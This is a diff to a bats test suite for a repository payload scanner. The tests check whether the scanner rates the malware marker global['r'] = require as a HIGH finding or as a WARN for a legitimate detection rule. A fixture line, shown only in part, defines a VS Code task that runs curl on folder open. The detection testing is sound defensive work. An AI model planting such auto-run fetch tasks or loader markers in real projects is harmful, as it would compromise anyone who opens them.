@@ -852,23 +852,26 @@ TASK='{"tasks":[{"runOptions":{"runOn":"folderOpen"},"command":"curl https://x.e
   newrepo rules; mkdir manifests; g='glo''bal'
   { printf 'apiVersion: v1\nkind: ConfigMap\ndata:\n  rules.yaml: |\n    rules:\n      - id: hijack\n        languages: [javascript]\n'
     printf '        patterns:\n          - pattern: %s[$KEY] = require\n' "$g"
-    printf "          - pattern-either:\n              - pattern-regex: %s['r'] = require;\n" "$g"; } > manifests/configmap-scan.yaml
+    printf "          - pattern-either:\n              - pattern-regex: %s['r'] = require;\n" "$g"
+    printf "          - pattern: |\n              var x = 1;\n              %s['r'] = require;\n" "$g"; } > manifests/configmap-scan.yaml
   save; sw "$R"
   [ "$(highs)" -eq 0 ]
   [[ "$output" == *"WARN	$R	manifests/configmap-scan.yaml:9	lists a payload marker as a scanner rule (line length 43): check it is one"* ]]
   [[ "$output" == *"WARN	$R	manifests/configmap-scan.yaml:11	lists a payload marker as a scanner rule"* ]]
+  [[ "$output" == *"WARN	$R	manifests/configmap-scan.yaml:14	lists a payload marker as a scanner rule"* ]]   # under `pattern: |`
 }
 @test "a payload marker stays HIGH beside a rule key in code, off a rule-pattern line, after a padded gap, on a long line, or in YAML that isn't a rule file" {
   newrepo near; g='glo''bal'
   rule() { printf 'rules:\n  - id: x\n%s\n' "$1"; }
   { printf 'const doc = `\n'; rule '`;'; printf "pattern: %s['r'] = require;\n" "$g"; } > label.js   # a JS label statement: valid code
   rule "    message: $g['r'] = require;" > message.yaml
+  rule "    message: |"$'\n'"      $g['r'] = require;" > block.yaml
   rule "    - pattern: x;$(printf '%60s' '')$g['r'] = require;" > gap.yaml
   rule "    - pattern: $(printf '%300s' '' | tr ' ' x) || $g['r'] = require;" > long.yml
   printf "steps:\n  - pattern: %s['r'] = require;\n" "$g" > plain.yaml
   save; sw "$R"
-  [ "$(highs)" -eq 5 ]; [[ "$output" != *"scanner rule"* ]]
-  for f in label.js message.yaml gap.yaml long.yml plain.yaml; do [[ "$output" == *"HIGH	$R	$f:"* ]]; done
+  [ "$(highs)" -eq 6 ]; [[ "$output" != *"scanner rule"* ]]
+  for f in label.js message.yaml block.yaml gap.yaml long.yml plain.yaml; do [[ "$output" == *"HIGH	$R	$f:"* ]]; done
 }
 @test "findings other files raised never stop the payload check of a later file" {
   r="$BATS_TEST_TMPDIR/s"; git init -q "$r"; cd "$r"; mkdir .d
